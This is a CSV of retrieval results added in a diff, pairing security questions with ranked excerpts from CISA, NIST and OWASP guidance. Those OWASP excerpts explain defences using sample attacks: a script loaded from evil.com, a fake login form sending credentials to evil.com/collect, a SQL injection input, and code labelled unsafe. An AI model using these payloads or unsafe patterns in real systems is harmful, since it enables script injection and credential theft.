@@ -1,0 +1,1356 @@
+question,rank,chunk_id,similarity_score,title,source_url,chunk_text
+How can I recognize and safely report a phishing message?,1,cisa_phishing_tip_sheet.txt:1,0.786603,Secure Our World: Phishing Tip Sheet,https://www.cisa.gov/sites/default/files/2024-09/Secure-Our-World-Phishing-Tip-Sheet.pdf,"Recognize, report, and delete suspicious messages
+
+Phishing messages try to make people open an unsafe attachment, follow a misleading link, or disclose sensitive information. Watch for urgency, unusual sender details, unexpected requests for personal or financial information, and links or attachments that you did not expect.
+
+If the message could be legitimate, verify it through a known contact method or by opening the official site independently. Avoid replying, following links, or opening attachments in the suspicious message. Report it with the mail client's reporting feature or the organization's approved channel, then delete it."
+How can I recognize and safely report a phishing message?,2,cisa_recognize_and_report_phishing.txt:1,0.782889,CISA Secure Our World - Recognize and Report Phishing,https://www.cisa.gov/secure-our-world/recognize-and-report-phishing,"Recognize and Report Phishing (CISA, Secure Our World)
+
+What phishing is:
+Criminals send deceptive emails, text messages, social media messages, or phone calls, often posing as trusted people or organizations, to trick victims into opening harmful links or attachments or sharing personal information.
+
+How to recognize phishing:
+- Urgent or emotional language that pressures you to act quickly.
+- Requests for personal or financial information.
+- Untrusted shortened URLs and look-alike sender addresses or links.
+- Good spelling and grammar no longer reliably indicate a legitimate message.
+
+What to do:
+- Resist: do not click on suspicious offers, links, or attachments.
+- Report: use the sender's report option or your email provider's ""report spam"" or ""report phishing"" feature.
+- Delete: remove the message without replying, opening attachments, or clicking any link, including ""unsubscribe"" links.
+- Verify independently: if a message might be real, contact the company or person through a website or phone number you already trust, not the contact details in the message.
+
+Other protections that reduce phishing risk:
+- Use strong, unique passwords and a password manager.
+- Turn on multifactor authentication (MFA) for important accounts.
+- Install software updates promptly."
+How can I recognize and safely report a phishing message?,3,owasp_credential_stuffing_prevention.txt:6,0.345876,OWASP Credential Stuffing Prevention Cheat Sheet,https://cheatsheetseries.owasp.org/cheatsheets/Credential_Stuffing_Prevention_Cheat_Sheet.html,"of the application yourself, or use the [API](https://haveibeenpwned.com/API/v3#PwnedPasswords).
+
+### Notify users about unusual security events
+
+When suspicious or unusual activity is detected, it may be appropriate to notify or warn the user. However, care should be taken that the user does not get overwhelmed with a large number of notifications that are not important to them, or they will just start to ignore or delete them.  Additionally, due to frequent reuse of passwords across multiple sites, the possibility that the users email account has also been compromised should be considered.
+
+For example, it would generally not be appropriate to notify a user that there had been an attempt to login to their account with an incorrect password. However, if there had been a login with the correct password, but which had then failed the subsequent MFA check, the user should be notified so that they can change their password.  Subsequently, should the user request multiple password resets from different devices or IP addresses, it may be appropriate to prevent further access to the account pending further user verification processes.
+
+Details related to current or recent logins should also be made visible to the user. For example, when they login to the application, the date, time and location of their previous login attempt could be displayed to them. Additionally, if the application supports concurrent sessions, the user should be able to view a list of all active sessions, and to terminate any other sessions that are not legitimate.
+
+## References
+
+- [OWASP: Credential Stuffing](https://community.owasp.org/attacks/Credential_stuffing)
+- [NIST SP 800-63B-4: Password Verifiers](https://pages.nist.gov/800-63-4/sp800-63b.html#passwordver)"
+What should I do if I clicked a suspicious link or suspect a cybersecurity incident?,1,cisa_recognize_and_report_phishing.txt:1,0.576711,CISA Secure Our World - Recognize and Report Phishing,https://www.cisa.gov/secure-our-world/recognize-and-report-phishing,"Recognize and Report Phishing (CISA, Secure Our World)
+
+What phishing is:
+Criminals send deceptive emails, text messages, social media messages, or phone calls, often posing as trusted people or organizations, to trick victims into opening harmful links or attachments or sharing personal information.
+
+How to recognize phishing:
+- Urgent or emotional language that pressures you to act quickly.
+- Requests for personal or financial information.
+- Untrusted shortened URLs and look-alike sender addresses or links.
+- Good spelling and grammar no longer reliably indicate a legitimate message.
+
+What to do:
+- Resist: do not click on suspicious offers, links, or attachments.
+- Report: use the sender's report option or your email provider's ""report spam"" or ""report phishing"" feature.
+- Delete: remove the message without replying, opening attachments, or clicking any link, including ""unsubscribe"" links.
+- Verify independently: if a message might be real, contact the company or person through a website or phone number you already trust, not the contact details in the message.
+
+Other protections that reduce phishing risk:
+- Use strong, unique passwords and a password manager.
+- Turn on multifactor authentication (MFA) for important accounts.
+- Install software updates promptly."
+What should I do if I clicked a suspicious link or suspect a cybersecurity incident?,2,cisa_phishing_tip_sheet.txt:1,0.533758,Secure Our World: Phishing Tip Sheet,https://www.cisa.gov/sites/default/files/2024-09/Secure-Our-World-Phishing-Tip-Sheet.pdf,"Recognize, report, and delete suspicious messages
+
+Phishing messages try to make people open an unsafe attachment, follow a misleading link, or disclose sensitive information. Watch for urgency, unusual sender details, unexpected requests for personal or financial information, and links or attachments that you did not expect.
+
+If the message could be legitimate, verify it through a known contact method or by opening the official site independently. Avoid replying, following links, or opening attachments in the suspicious message. Report it with the mail client's reporting feature or the organization's approved channel, then delete it."
+What should I do if I clicked a suspicious link or suspect a cybersecurity incident?,3,nist_sp800_61r3_incident_response.txt:1,0.415537,Incident Response Recommendations and Considerations for Cybersecurity Risk Management (SP 800-61 Rev. 3),https://csrc.nist.gov/pubs/sp/800/61/r3/final,"Prepare, detect, respond, recover
+
+Integrate incident response into organizational cybersecurity risk management. Governance, asset identification, and preventive controls support preparation. Define responsibilities and communication channels in advance so staff know how to escalate a suspicious event and who can make response decisions.
+
+When an incident is suspected, analyze available evidence, establish scope and impact, and coordinate containment and recovery. Preserve relevant records during investigation. Use prioritized, verified restoration and communicate recovery status to stakeholders. Feed lessons learned into plans, controls, and future training."
+How should an application prevent SQL injection in database queries?,1,owasp_sql_injection_prevention.txt:1,0.726287,OWASP SQL Injection Prevention Cheat Sheet,https://cheatsheetseries.owasp.org/cheatsheets/SQL_Injection_Prevention_Cheat_Sheet.html,"# SQL Injection Prevention Cheat Sheet
+
+## Introduction
+
+A SQL injection attack occurs when untrusted data (usually strings) becomes part of a query's SQL syntax, modifying the logic of the SQL request.
+
+The malicious data can come from various sources such as:
+
+- an HTTP request (for example, from a malicious user);
+- an LDAP directory;
+- an incoming email;
+- a third party REST API service;
+- the database itself.
+
+**Impact:** A successful SQL injection attack can, depending on database features and privileges, read data from the database, modify database data (insert/update/delete), execute administration operations on the database (such as shutdown the DBMS), recover the content of a given file existing on the DBMS file system or write files into the file system, and, in some cases, execute operating system commands.
+
+**Resolution:** define the SQL structure separately from its data values, then bind those values through the database API:
+
+- use parameterized queries for dynamic data values;
+- use fixed application-owned choices for dynamic table names, column names, sort order (`ASC`, `DESC`), etc.
+
+These controls apply regardless of whether data comes from an HTTP request, another service, or previously stored data.
+
+A related class of vulnerability affects object-relational mapping (ORM) frameworks, such as JPA/Hibernate, which have their own query language (JPQL/HQL). Applications using these frameworks might be vulnerable to injections of these query languages:
+
+- JPQL injections (JPA);
+- HQL injections (Hibernate).
+
+For other injection types, see the [Injection Prevention Cheat Sheet](Injection_Prevention_Cheat_Sheet.md).
+
+## Examples of injections
+
+### Basic SQL injection
+
+A simple SQL injection flaw in Java is shown below. The ""customerName"" parameter is simply concatenated to build the query and an attacker can enter SQL code into that query and the application would take the attacker's code and execute it on the database.
+
+```java
+// UNSAFE!
+String query = ""SELECT account_balance FROM user_data WHERE user_name = '""
+    + request.getParameter(""customerName"") + ""'"";
+Statement statement = connection.createStatement();
+ResultSet results = statement.executeQuery(query);
+```
+
+As explained below, the recommended safe implementation would use parameterized queries, using `?` as placeholders for the values:
+
+```java
+String query = ""SELECT account_balance FROM user_data WHERE user_name = ?"";
+PreparedStatement statement = connection.prepareStatement(query);
+statement.setString(1, customerName);
+ResultSet results = statement.executeQuery();
+```
+
+An input such as `tom' or '1'='1` is treated as the literal username to match, not as a condition added to the query. Parameter binding prevents this value from changing SQL syntax; it does not decide whether the caller may access the matching account.
+
+### SQL injection with Procedure Calls
+
+SQL injections can happen as well in procedure calls:
+
+```java
+// UNSAFE
+CallableStatement statement = connection.prepareCall(""{call sp_updateAccountBalance('"" + customerName + ""' , "" + amount + "")}"");
+statement.execute();
+```
+
+As below, the recommended implementation uses parameterized queries:
+
+```java
+CallableStatement statement = connection.prepareCall(""{call sp_updateAccountBalance(?,?)}"");
+statement.setString(1, customerName);
+statement.setBigDecimal(2, amount);
+statement.execute();
+```
+
+While this prevents injection when calling the procedure, the procedure itself might still be vulnerable to SQL injection, as explained in [SQL Injection inside stored Procedures and Functions](#sql-injection-inside-stored-procedures-and-functions).
+
+### SQL Injection in ORM Query Languages
+
+Some ORM frameworks"
+How should an application prevent SQL injection in database queries?,2,owasp_attack_sql_injection.txt:4,0.576340,OWASP SQL Injection (Attack),https://owasp.org/www-community/attacks/SQL_Injection,"certain escaped meta-characters
+- Use stored procedures to hide the injected meta-characters
+
+Manually escaping characters in input to SQL queries can help, but it
+will not make your application secure from SQL injection attacks.
+
+Another solution commonly proposed for dealing with SQL injection
+attacks is to use stored procedures. Although stored procedures prevent
+some types of SQL injection attacks, they fail to protect against many
+others. For example, the following PL/SQL procedure is vulnerable to the
+same SQL injection attack shown in the first example.
+
+```
+procedure get_item (
+    itm_cv IN OUT ItmCurTyp,
+    usr in varchar2,
+    itm in varchar2)
+is
+    open itm_cv for ' SELECT * FROM items WHERE ' ||
+            'owner = '''|| usr ||
+            ' AND itemname = ''' || itm || '''';
+end get_item;
+```
+
+Stored procedures typically help prevent SQL injection attacks by
+limiting the types of statements that can be passed to their parameters.
+However, there are many ways around the limitations and many interesting
+statements that can still be passed to stored procedures. Again, stored
+procedures can prevent some exploits, but they will not make your
+application secure against SQL injection attacks.
+
+## Related [Attacks](https://owasp.org/www-community/attacks/)
+
+- [SQL Injection Bypassing WAF](https://owasp.org/www-community/attacks/SQL_Injection_Bypassing_WAF)
+- [Blind SQL Injection](Blind_SQL_Injection)
+- [Code Injection](Code_Injection)
+- [Double Encoding](../Double_Encoding)
+- [ORM Injection](https://wstg.owasp.org/v4.1/4-Web_Application_Security_Testing/07-Input_Validation_Testing/05.7-Testing_for_ORM_Injection)
+
+## References
+
+- [SQL Injection Knowledge Base](https://book.hacktricks.xyz/pentesting-web/sql-injection) - A reference guide for MySQL, MSSQL and Oracle SQL Injection attacks.
+- [GreenSQL Open Source SQL Injection Filter](https://web.archive.org/web/20160305000000/http://www.greensql.net/) - An Open Source database firewall used to protect databases from SQL injection attacks.
+
+[Category:Injection](https://owasp.org/www-community/Injection_Flaws)"
+How should an application prevent SQL injection in database queries?,3,owasp_sql_injection_prevention.txt:2,0.564106,OWASP SQL Injection Prevention Cheat Sheet,https://cheatsheetseries.owasp.org/cheatsheets/SQL_Injection_Prevention_Cheat_Sheet.html,"```java
+CallableStatement statement = connection.prepareCall(""{call sp_updateAccountBalance(?,?)}"");
+statement.setString(1, customerName);
+statement.setBigDecimal(2, amount);
+statement.execute();
+```
+
+While this prevents injection when calling the procedure, the procedure itself might still be vulnerable to SQL injection, as explained in [SQL Injection inside stored Procedures and Functions](#sql-injection-inside-stored-procedures-and-functions).
+
+### SQL Injection in ORM Query Languages
+
+Some ORM frameworks such as [Hibernate](https://hibernate.org/) use dedicated query languages, such as Hibernate Query Language (HQL), which may suffer from the same injection problems ([HQL Injection](https://cwe.mitre.org/data/definitions/564.html)):
+
+```java
+// UNSAFE: HQL injection!
+Query unsafeHQLQuery = session.createQuery(""from Inventory where productID='""+userSuppliedParameter+""'"");
+```
+
+Parameterized queries are the recommended solution here as well:
+
+```java
+// Here is a safe version of the same query using named parameters
+Query safeHQLQuery = session.createQuery(""from Inventory where productID=:productid"");
+safeHQLQuery.setParameter(""productid"", userSuppliedParameter);
+```
+
+### SQL Injection inside stored Procedures and Functions
+
+**Binding procedure arguments protects the call, not dynamic SQL constructed inside the procedure.**
+
+Use static SQL with parameters, or separately bind data values in internal dynamic queries instead of concatenating them into SQL text. [Microsoft's secure dynamic SQL guidance](https://learn.microsoft.com/en-us/sql/connect/ado-net/sql/writing-secure-dynamic-sql?view=sql-server-ver17) calls for reviewing procedures that construct SQL and parameterizing their commands.
+
+For example, [PostgreSQL documents `EXECUTE ... USING` for binding values](https://www.postgresql.org/docs/current/plpgsql-statements.html#PLPGSQL-STATEMENTS-EXECUTING-DYN) and `format('%I', ...)` for quoting identifiers. Select identifiers from fixed application-owned mappings. Identifier quoting protects SQL syntax, but does not restrict which tables the application may select.
+
+## Primary Defenses
+
+The preferred patterns are:
+
+- **parameterized queries** when including dynamic data in SQL requests;
+- for structural parts that cannot be parameterized (table names, column names, sort direction), map user choices to a **strict allow-list** of fixed, application-owned values.
+
+Relying on manually escaping dynamic inputs is error-prone and is strongly discouraged.
+
+### Parameterized Queries
+
+Define the SQL structure separately from its data values and bind those values through the database API, as shown in the [Basic SQL injection](#basic-sql-injection) example. Concatenating untrusted values into the query before preparing it defeats this protection.
+
+See the [Query Parameterization Cheat Sheet](Query_Parameterization_Cheat_Sheet.md) for additional examples of parameterized queries in several languages, including Java, .NET, Ruby, PHP, Cold Fusion, Perl, and Rust. Other examples can be found at [Bobby Tables](https://bobby-tables.com/).
+
+### Allow-List Input Validation
+
+Parameter markers represent data values, not table names, column names, or SQL keywords such as `ASC` and `DESC`; see the [PDO parameter-marker limitations](https://www.php.net/manual/en/pdo.prepare.php). Keep these structural choices fixed in code where possible. When users need to select among them, map their selection to a small set of application-owned values allowed for that query and reject anything else. In this example, `tableName` can only hold one of two fixed values, so it can be appended to the query:
+
+```java
+String tableName;
+switch(PARAM) {
+  case ""room"":
+    tableName = ""roomTable"";
+    break;
+  case ""floor"":
+    tableName = ""floorTable"";
+    break;
+  default:
+    throw new InputValidationException(""unexpected table name"");
+}
+```
+
+Map a requested sort direction the same way, to the literal `ASC` or `DESC`, rather than appending the supplied text.
+
+### Manually escaping (STRONGLY DISCOURAGED)
+
+**Do not manually escape untrusted values to construct SQL queries. Use parameterized queries instead.**
+
+Manually escaping the values into the SQL string is error-prone and attempts to do"
+What protections help prevent cross-site scripting (XSS)?,1,owasp_xss_prevention.txt:1,0.809389,OWASP Cross Site Scripting Prevention Cheat Sheet,https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html,"# Cross Site Scripting Prevention Cheat Sheet
+
+## Introduction
+
+This cheat sheet helps developers prevent XSS vulnerabilities.
+
+Cross-Site Scripting (XSS) is a misnomer. Originally this term was derived from early versions of the attack that were primarily focused on stealing data cross-site. Since then, the term has widened to include injection of basically any content. XSS attacks are serious and can lead to account impersonation, observing user behavior, loading external content, stealing sensitive data, and more.
+
+**This cheatsheet contains techniques to prevent or limit the impact of XSS. Since no single technique will solve XSS, using the right combination of defensive techniques will be necessary to prevent XSS.**
+
+## Framework Security
+
+Fortunately, applications built with modern web frameworks have fewer XSS bugs, because these frameworks steer developers towards good security practices and help mitigate XSS by using templating, auto-escaping, and more. However, developers need to know that problems can occur if frameworks are used insecurely, such as:
+
+- _escape hatches_ that frameworks use to directly manipulate the DOM
+- React’s `dangerouslySetInnerHTML` without sanitizing the HTML
+- Unvalidated URL values: [React 19 blocks `javascript:` URLs in `src` and `href`](https://react.dev/blog/2024/04/25/react-19-upgrade-guide#other-breaking-changes), but this does not replace application-specific [URL validation](#xss-prevention-rules-summary)
+- Angular’s `bypassSecurityTrustAs*` functions
+- Lit's `unsafeHTML` function
+- Polymer's `inner-h-t-m-l` attribute and `htmlLiteral` function
+- Template injection
+- Out of date framework plugins or components
+- and more
+
+When you use a modern web framework, you need to know how your framework prevents XSS and where it has gaps. There will be times where you need to do something outside the protection provided by your framework, which means that Output Encoding and HTML Sanitization can be critical. OWASP will be producing framework specific cheatsheets for React, Vue, and Angular.
+
+## XSS Defense Philosophy
+
+XSS happens when an application puts untrusted data into a page in a way that lets the browser treat it as code. For example, a user's comment that should appear as plain text instead runs as JavaScript or adds HTML the attacker controls. Untrusted data is anything your application did not create itself, such as form input, URL parameters, data stored by users, and responses from other services.
+
+To prevent XSS, every place where untrusted data is added to the page needs protection. Coverage is what matters: an application that protects 99 places and misses one is still vulnerable. Many frameworks escape every value they render by default, whether it is trusted or not. We recommend this approach, because it does not depend on deciding correctly which data is untrusted.
+
+The appropriate protection depends on how the data is used. Prefer safe APIs that treat data as text. When inserting data into a context that interprets syntax, use the appropriate context-specific output encoding. When an application needs to accept user-authored HTML, use a maintained HTML sanitizer. Input validation can enforce expected formats, but it does not replace these protections. Framework security features help prevent XSS, but unsafe APIs and framework bypasses can reintroduce vulnerabilities.
+
+## Output Encoding
+
+When you need"
+What protections help prevent cross-site scripting (XSS)?,2,owasp_content_security_policy.txt:1,0.767341,OWASP Content Security Policy Cheat Sheet,https://cheatsheetseries.owasp.org/cheatsheets/Content_Security_Policy_Cheat_Sheet.html,"# Content Security Policy Cheat Sheet
+
+## Introduction
+
+This article brings forth a way to integrate the __defense in depth__ concept to the client-side of web applications. By injecting the Content-Security-Policy (CSP) headers from the server, the browser is aware and capable of protecting the user from dynamic calls that will load content into the page currently being visited.
+
+## Context
+
+The increase in XSS (Cross-Site Scripting), clickjacking, and cross-site leak vulnerabilities demands a more __defense in depth__ security approach.
+
+### Defense against XSS
+
+CSP defends against XSS attacks in the following ways:
+
+#### 1. Restricting Inline Scripts
+
+By preventing the page from executing inline scripts, attacks like injecting
+
+```html
+<script>document.body.innerHTML='defaced'</script>
+```
+
+ will not work.
+
+#### 2. Restricting Remote Scripts
+
+By preventing the page from loading scripts from arbitrary servers, attacks like injecting
+
+```html
+<script src=""https://evil.com/hacked.js""></script>
+```
+
+will not work.
+
+#### 3. Restricting Unsafe JavaScript
+
+By preventing the page from executing text-to-JavaScript functions like `eval`, the website will be safe from vulnerabilities like the this:
+
+```js
+// A Simple Calculator
+var op1 = getUrlParameter(""op1"");
+var op2 = getUrlParameter(""op2"");
+var sum = eval(`${op1} + ${op2}`);
+console.log(`The sum is: ${sum}`);
+```
+
+#### 4. Restricting Form submissions
+
+By restricting where HTML forms on your website can submit their data, injecting phishing forms won't work either.
+
+```html
+<form method=""POST"" action=""https://evil.com/collect"">
+<h3>Session expired! Please login again.</h3>
+<label>Username</label>
+<input type=""text"" name=""username""/>
+
+<label>Password</label>
+<input type=""password"" name=""pass""/>
+
+<input type=""Submit"" value=""Login""/>
+</form>
+```
+
+#### 5. Restricting Objects
+
+And by restricting the HTML [object](https://developer.mozilla.org/en-US/docs/Web/HTML/Element/object) tag, it also won't be possible for an attacker to inject malicious flash/Java/other legacy executables on the page.
+
+### Defense against framing attacks
+
+Attacks like clickjacking and some variants of browser side-channel attacks (xs-leaks) require a malicious website to load the target website in a frame.
+
+Historically the `X-Frame-Options` header has been used for this, but it has been obsoleted by the `frame-ancestors` CSP directive.
+
+### Defense in Depth
+
+A strong CSP provides an effective __second layer__ of protection against various types of vulnerabilities, especially XSS. Although CSP doesn't prevent web applications from *containing* vulnerabilities, it can make those vulnerabilities significantly more difficult for an attacker to exploit.
+
+Even on a fully static website, which does not accept any user input, a CSP can be used to enforce the use of [Subresource Integrity (SRI)](https://developer.mozilla.org/en-US/docs/Web/Security/Subresource_Integrity). This can help prevent malicious code from being loaded on the website if one of the third-party sites hosting JavaScript files (such as analytics scripts) is compromised.
+
+With all that being said, CSP __should not__ be relied upon as the only defensive mechanism against XSS. You must still follow good development practices such as the ones described in [Cross-Site Scripting Prevention Cheat Sheet](Cross_Site_Scripting_Prevention_Cheat_Sheet.md), and then deploy CSP on top of that as a bonus security layer.
+
+## Policy Delivery
+
+You can deliver a Content Security Policy to your website in three ways.
+
+### 1. Content-Security-Policy Header
+
+Send a Content-Security-Policy HTTP response header from your web server.
+
+```text
+Content-Security-Policy: ...
+```
+
+Using a header is the preferred way and supports the full CSP"
+What protections help prevent cross-site scripting (XSS)?,3,owasp_xss_prevention.txt:7,0.670673,OWASP Cross Site Scripting Prevention Cheat Sheet,https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html,"to Cross Site Scripting) is to convert untrusted input into a safe form where the input is displayed as **data** to the user without executing as **code** in the browser. The following charts provides a list of critical output encoding methods needed to stop Cross Site Scripting.
+
+Encoding Type: HTML Entity
+Encoding Mechanism: Convert `&` to `&amp;`, Convert `<` to `&lt;`, Convert `>` to `&gt;`, Convert `""` to `&quot;`, Convert `'` to `&#x27`
+
+Encoding Type: HTML Attribute Encoding
+Encoding Mechanism: Use a framework or library encoder for quoted HTML text attributes and surround the value with `""` or `'`. Encoding every space or non-alphanumeric character is unnecessary. This does not validate URLs or encode JavaScript, CSS, or HTML contained in an attribute.
+
+Encoding Type: URL Encoding
+Encoding Mechanism: Use standard percent encoding, as specified in the [W3C specification](http://www.w3.org/TR/html401/interact/forms.html#h-17.13.4.1), to encode parameter values. Be cautious and only encode parameter values, not the entire URL or path fragments of a URL.
+
+Encoding Type: JavaScript Encoding
+Encoding Mechanism: Use a library encoder for JavaScript string data in the actual surrounding context. It must protect the string delimiters and, when embedded in HTML, the enclosing script or attribute. Follow the library's supported contexts; hex or Unicode escapes alone are not a substitute for that contract.
+
+Encoding Type: CSS Hex Encoding
+Encoding Mechanism: CSS encoding supports both `\XX` and `\XXXXXX` formats. To ensure proper encoding, consider these options: (a) Add a space after the CSS encode (which will be ignored by the CSS parser), or (b) use the full six-character CSS encoding format by zero-padding the value. For example, `A` becomes `\41` (short format) or `\000041` (full format). Alphanumeric characters (letters A to Z, a to z, and digits 0 to 9) remain unencoded.
+
+## Common Anti-patterns: Ineffective Approaches to Avoid
+
+Defending against XSS is hard. For that reason, some have sought shortcuts to preventing XSS.
+
+We're going to examine two common [anti-patterns](https://en.wikipedia.org/wiki/Anti-pattern) that frequently show up in ancient posts, but are still commonly cited as solutions in modern posts about XSS defense on programmer forums such as Stack Overflow and other developer hangouts.
+
+### Sole Reliance on Content-Security-Policy (CSP) Headers
+
+First, let us be clear, we are a strong proponent of CSP when it is used properly. In the context of XSS defense, CSP works best when it it is:
+
+- Used as a defense-in-depth technique.
+- Customized for each individual application rather than being deployed as a one-size-fits-all enterprise solution.
+
+What we are against is a blanket CSP policy for the entire enterprise. Problems with that approach are:
+
+#### Problem 1 - Assumption Browser Versions Support CSP Equally
+
+There usually is an implicit assumption that all the customer browsers support all the CSP constructs that your blanket CSP policy is using. Furthermore, this assumption often is done without testing the explicitly the `User-Agent` request header to see if it indeed is a supported browser type and rejecting the use of the site if it is not. Why? Because most businesses don't want to"
+How can a web application securely store user passwords?,1,owasp_password_storage.txt:1,0.608260,OWASP Password Storage Cheat Sheet,https://cheatsheetseries.owasp.org/cheatsheets/Password_Storage_Cheat_Sheet.html,"# Password Storage Cheat Sheet
+
+## Introduction
+
+This cheat sheet advises you on the proper methods for storing passwords for authentication. When passwords are stored, they must be protected from an attacker even if the application or database is compromised. Fortunately, a majority of modern languages and frameworks provide built-in functionality to help store passwords safely.
+
+Passwords should never be stored in plain text. Instead, they must be protected using strong, slow hashing algorithms such as Argon2id, bcrypt, or PBKDF2. A unique salt must be added to each password to prevent attackers from using precomputed lookup tables like rainbow tables. Fast hashing algorithms such as SHA‑256 are not suitable for password storage because they allow attackers to perform large numbers of guesses quickly. Using slow, memory‑hard algorithms makes brute‑force attacks significantly more difficult, expensive, and time‑consuming.
+
+To sum up our recommendations:
+
+- **Use [Argon2id](#argon2id) with a minimum configuration of 19 MiB of memory, an iteration count of 2, and 1 degree of parallelism.**
+- **If [Argon2id](#argon2id) is not available, use [scrypt](#scrypt) with a minimum CPU/memory cost parameter of (2^17), a minimum block size of 8 (1024 bytes), and a parallelization parameter of 1.**
+- **For legacy systems using [bcrypt](#bcrypt), use a work factor of 10 or more and with a password limit of 72 bytes.**
+- **If FIPS-140 compliance is required, use [PBKDF2](#pbkdf2) with a work factor of 600,000 or more and set with an internal hash function of HMAC-SHA-256.**
+- **Consider using a [pepper](#peppering) to provide additional defense in depth (though alone, it provides no additional secure characteristics).**
+
+## Background
+
+### Hashing vs Encryption
+
+Hashing and encryption can keep sensitive data safe, but in almost all circumstances, **Passwords should be securely hashed using modern, adaptive hashing algorithms (e.g., Argon2id, bcrypt, or PBKDF2), rather than encrypted or stored in plaintext.**
+
+Because **hashing is a one-way function** (i.e., it is impossible to ""decrypt"" a hash and obtain the original plaintext value), it is the most appropriate approach for password validation. Even if an attacker obtains the hashed password, they cannot use it to log in as the victim.
+
+Since **encryption is a two-way function**, attackers can retrieve the original plaintext from the encrypted data. It can be used to store data such as a user's address since this data is displayed in plaintext on the user's profile. Hashing their address would result in a garbled mess.
+
+The only time encryption should be used in passwords is in edge cases where it is necessary to obtain the original plaintext password. This might be necessary if the application needs to use the password to authenticate with another system that does not support a modern way to programmatically grant access, such as OpenID Connect (OIDC). Wherever possible, an alternative architecture should be used to avoid the need to store passwords in an encrypted form.
+
+For further guidance on encryption, see the [Cryptographic Storage Cheat Sheet](Cryptographic_Storage_Cheat_Sheet.md).
+
+### When Password Hashes Can Be Cracked
+
+**Strong passwords stored with modern hashing algorithms and using hashing best practices"
+How can a web application securely store user passwords?,2,owasp_authentication.txt:11,0.595159,OWASP Authentication Cheat Sheet,https://cheatsheetseries.owasp.org/cheatsheets/Authentication_Cheat_Sheet.html,"hardware-backed. Relying parties should not assume that keys are hardware-backed and non-exportable unless this is verified (for example, via authenticator properties or attestation).
+
+## Password Managers
+
+Password managers are programs, browser plugins, or web services that automate the management of a large quantity of different credentials. Most password managers have functionality to allow users to easily use them on websites, either:
+(a) by pasting the passwords into the login form
+-- or --
+(b) by simulating the user typing them in.
+
+Web applications should not make the job of password managers more difficult than necessary by observing the following recommendations:
+
+- Use standard HTML forms for username and password input with appropriate `type` attributes.
+- Avoid plugin-based login pages (such as Flash or Silverlight).
+- Implement a reasonable maximum password length, at least 64 characters, as discussed in the [Implement Proper Password Strength Controls section](#implement-proper-password-strength-controls).
+- Allow any printable characters to be used in passwords.
+- Allow users to paste into the username, password, and MFA fields.
+- Allow users to navigate between the username and password field with a single press of the `Tab` key.
+
+## Changing A User's Registered Email Address
+
+User email addresses often change. The following process is recommended to handle such situations in a system:
+
+*Note: The process is less stringent with [Multifactor Authentication](https://cheatsheetseries.owasp.org/cheatsheets/Multifactor_Authentication_Cheat_Sheet.html), as proof-of-identity is stronger than relying solely on a password.*
+
+### Recommended Process If the User HAS [Multifactor Authentication](https://cheatsheetseries.owasp.org/cheatsheets/Multifactor_Authentication_Cheat_Sheet.html) Enabled
+
+1. Confirm the validity of the user's authentication cookie/token. If not valid, display a login screen.
+2. Describe the process for changing the registered email address to the user.
+3. Ask the user to submit a proposed new email address, ensuring it complies with system rules.
+4. Request the use of [Multifactor Authentication](https://cheatsheetseries.owasp.org/cheatsheets/Multifactor_Authentication_Cheat_Sheet.html) for identity verification.
+5. Store the proposed new email address as a pending change.
+6. Create and store **two** time-limited nonces for (a) system administrators' notification, and (b) user confirmation.
+7. Send two email messages with links that include those nonces:
+
+    - A **notification-only email message** to the current address, alerting the user to the impending change and providing a link to report unexpected activity.
+
+    - A **confirmation-required email message** to the proposed new address, instructing the user to confirm the change and providing a link for unexpected situations.
+
+8. Handle responses from the links accordingly.
+
+### Recommended Process If the User DOES NOT HAVE Multifactor Authentication Enabled
+
+1. Confirm the validity of the user's authentication cookie/token. If not valid, display a login screen.
+2. Describe the process for changing the registered email address to the user.
+3. Ask the user to submit a proposed new email address, ensuring it complies with system rules.
+4. Request the user's current password for identity verification.
+5. Store the proposed new email address as a pending change.
+6. Create and store three time-limited nonces for system administrators' notification, user confirmation, and an additional step for password reliance.
+7. Send two email messages with links to those nonces:
+
+    - A **confirmation-required email"
+How can a web application securely store user passwords?,3,owasp_forgot_password.txt:3,0.574557,OWASP Forgot Password Cheat Sheet,https://cheatsheetseries.owasp.org/cheatsheets/Forgot_Password_Cheat_Sheet.html,"and codes should be:
+
+- Generated using a [cryptographically secure random number generator](Cryptographic_Storage_Cheat_Sheet.md#secure-random-number-generation).
+    - It is also possible to use JSON Web Tokens (JWTs) in place of random tokens, although this can introduce additional vulnerability, such as those discussed in the [JSON Web Token Cheat Sheet](JSON_Web_Token_Cheat_Sheet.md).
+- Long enough to protect against brute-force attacks.
+- Linked to an individual user in the database.
+- Invalidated after they have been used.
+- Stored in a secure manner, as discussed in the [Password Storage Cheat Sheet](Password_Storage_Cheat_Sheet.md).
+
+### URL Tokens
+
+URL tokens are passed in the query string of the URL, and are typically sent to the user via email. The basic overview of the process is as follows:
+
+1. Generate a token for the user and attach it in the URL query string.
+2. Send this token to the user via email.
+   - Don't rely on the [Host](https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Host) header while creating the reset URLs to avoid [Host Header Injection](https://owasp.org/www-project-web-security-testing-guide/stable/4-Web_Application_Security_Testing/07-Input_Validation_Testing/17-Testing_for_Host_Header_Injection) attacks. The URL should either be hard-coded, or validated against a list of trusted domains. See [Input Validation: Host and Forwarded Headers](Input_Validation_Cheat_Sheet.md#host-and-forwarded-headers).
+   - Ensure that the URL is using HTTPS.
+3. The user receives the email, and browses to the URL with the attached token.
+   - Ensure that the reset password page adds the [Referrer Policy](https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Referrer-Policy) tag with the `no-referrer` value in order to avoid [referrer leakage](https://portswigger.net/kb/issues/00500400_cross-domain-referer-leakage).
+   - Implement appropriate protection to prevent users from brute-forcing tokens in the URL, such as rate limiting.
+4. If required, perform any additional validation steps such as requiring the user to answer [security questions](#security-questions).
+5. Let the user create a new password and confirm it. Ensure that the same password policy used elsewhere in the application is applied.
+
+*Note:* URL tokens can follow on the same behavior of the [PINs](#pins) by creating a restricted session from the token. Decision should be made based on the needs and the expertise of the developer.
+
+### PINs
+
+PINs are numbers (between 6 and 12 digits) that are sent to the user through a side-channel such as SMS.
+
+1. Generate a PIN.
+2. Send it to the user via SMS or another mechanism.
+   - Breaking the PIN up with spaces makes it easier for the user to read and enter.
+3. The user then enters the PIN along with their username on the password reset page.
+4. Create a limited session from that PIN that only permits the user to reset their password.
